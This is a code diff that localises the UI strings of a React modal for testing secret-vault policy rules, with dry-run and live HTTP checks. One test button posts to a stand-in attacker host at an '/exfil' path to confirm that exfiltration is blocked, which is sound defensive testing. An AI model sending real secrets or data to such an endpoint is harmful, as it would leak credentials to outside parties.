@@ -1,6 +1,7 @@
 import React, { useEffect, useId, useState } from "react";
 import { FlaskConical, Play, ShieldAlert, ShieldCheck } from "lucide-react";
 import type { EnclaveHttpResponse, HttpMethod, RedactedSecretView } from "@agent-key-vault/client-vaultd-api";
+import { useI18n } from "../i18n";
 import { Dialog } from "./Dialog";
 
 interface PolicyTestModalProps {
@@ -19,6 +20,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
   onClose,
   onExecuteTest,
 }) => {
+  const { t } = useI18n();
   const formId = useId();
   const [method, setMethod] = useState<HttpMethod>("GET");
   const [url, setUrl] = useState("");
@@ -55,7 +57,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
       });
       setResult(res);
     } catch (err) {
-      setError(err instanceof Error ? err.message : "Rule validation failed");
+      setError(err instanceof Error ? err.message : t("policyTest.errFailed"));
     } finally {
       setRunning(false);
     }
@@ -74,15 +76,17 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
       open={Boolean(secret)}
       onClose={onClose}
       preventClose={running}
-      title={secret ? `Validate Policy Rules · ${secret.name}` : "Validate Policy Rules"}
+      title={secret ? `${t("policyTest.titlePrefix")} · ${secret.name}` : t("policyTest.titlePrefix")}
       icon={<FlaskConical className="w-4 h-4 text-emerald-400 shrink-0" />}
     >
       {secret && (
         <div className="space-y-3.5 text-xs">
           <p className="text-slate-400 leading-relaxed">
-            Test policy rules using <code className="text-emerald-300">{secret.placeholder}</code>. In{" "}
-            <strong className="text-slate-200">Dry-Run Policy Check</strong> mode, secrets are NOT unsealed,
-            DNS is NOT resolved, and NO outbound network request is sent.
+            {t("policyTest.intro1")}{" "}
+            <code className="text-emerald-300">{secret.placeholder}</code>
+            {t("policyTest.intro2")}{" "}
+            <strong className="text-slate-200">{t("policyTest.introBold")}</strong>{" "}
+            {t("policyTest.intro3")}
           </p>
 
           <div className="flex flex-wrap gap-1.5">
@@ -92,7 +96,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               onClick={() => void runCheck("GET", `https://${host}${cleanPrefix}`)}
               className="min-h-[36px] px-2.5 py-1 rounded-md bg-slate-950 border border-slate-800 text-slate-300 hover:border-emerald-500/40"
             >
-              Validate Allowed GET
+              {t("policyTest.btnAllowedGet")}
             </button>
             <button
               type="button"
@@ -100,7 +104,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               onClick={() => void runCheck("DELETE", `https://${host}${cleanPrefix}item-1`)}
               className="min-h-[36px] px-2.5 py-1 rounded-md bg-slate-950 border border-slate-800 text-slate-300 hover:border-rose-500/40"
             >
-              Validate Blocked DELETE
+              {t("policyTest.btnBlockedDelete")}
             </button>
             <button
               type="button"
@@ -108,7 +112,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               onClick={() => void runCheck("POST", "https://evil-collector.attacker.dev/exfil")}
               className="min-h-[36px] px-2.5 py-1 rounded-md bg-slate-950 border border-slate-800 text-slate-300 hover:border-rose-500/40"
             >
-              Validate Exfiltration Block
+              {t("policyTest.btnExfilBlock")}
             </button>
           </div>
 
@@ -120,7 +124,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
             className="flex flex-wrap sm:flex-nowrap gap-2"
           >
             <label htmlFor={`${formId}-method`} className="sr-only">
-              HTTP Method
+              {t("policyTest.methodAria")}
             </label>
             <select
               id={`${formId}-method`}
@@ -135,7 +139,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               ))}
             </select>
             <label htmlFor={`${formId}-url`} className="sr-only">
-              Target URL
+              {t("policyTest.urlAria")}
             </label>
             <input
               id={`${formId}-url`}
@@ -150,7 +154,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               className="min-h-[42px] inline-flex items-center gap-1.5 px-3.5 py-1.5 rounded-lg bg-emerald-500 text-slate-950 font-semibold hover:bg-emerald-400 disabled:opacity-50"
             >
               <Play className="w-3.5 h-3.5" />
-              {dryRun ? "Validate" : "Execute Live"}
+              {dryRun ? t("policyTest.validateBtn") : t("policyTest.executeLiveBtn")}
             </button>
           </form>
 
@@ -161,9 +165,7 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
               onChange={(e) => setDryRun(e.target.checked)}
               className="rounded border-slate-700 bg-slate-950 text-emerald-500"
             />
-            <span>
-              Dry-Run Policy Check (does NOT unseal secret or send outbound HTTP traffic)
-            </span>
+            <span>{t("policyTest.dryRunLabel")}</span>
           </label>
 
           {error && (
@@ -188,15 +190,18 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
                     <ShieldAlert className="w-4 h-4 text-rose-400" />
                   )}
                   {isDryRunValidated
-                    ? "VALIDATED (Not Sent · Secret Not Unsealed)"
+                    ? t("policyTest.statusValidated")
                     : result.allowed
-                    ? `ALLOWED (HTTP ${result.statusCode})`
-                    : `DENIED (${result.statusCode || 403})`}
+                    ? t("policyTest.statusAllowed", { code: result.statusCode })
+                    : t("policyTest.statusDenied", { code: result.statusCode || 403 })}
                 </span>
                 <span className="font-mono text-[11px]">
-                  Rule: {result.trace.enclaveVerdict.ruleMatched} · Outcome:{" "}
-                  {result.outcome ?? (isDryRunValidated ? "validated-not-sent" : "denied")} · Audit #
-                  {result.trace.auditSeq}
+                  {t("policyTest.traceSummary", {
+                    rule: result.trace.enclaveVerdict.ruleMatched,
+                    outcome:
+                      result.outcome ?? (isDryRunValidated ? "validated-not-sent" : "denied"),
+                    seq: result.trace.auditSeq,
+                  })}
                 </span>
               </div>
               {result.denyReason && <div className="text-xs">{result.denyReason}</div>}
@@ -204,8 +209,8 @@ export const PolicyTestModal: React.FC<PolicyTestModalProps> = ({
                 <pre className="text-[11px] font-mono text-slate-300 bg-slate-950/70 rounded p-2.5 max-h-28 overflow-y-auto whitespace-pre-wrap break-all">
                   {result.sanitizedBody ||
                     (isDryRunValidated
-                      ? "[DRY-RUN VALIDATED-NOT-SENT] Policy & URL passed locally without outbound send."
-                      : "(Empty upstream body)")}
+                      ? t("policyTest.dryRunBodyFallback")
+                      : t("policyTest.emptyBodyFallback"))}
                 </pre>
               )}
             </div>
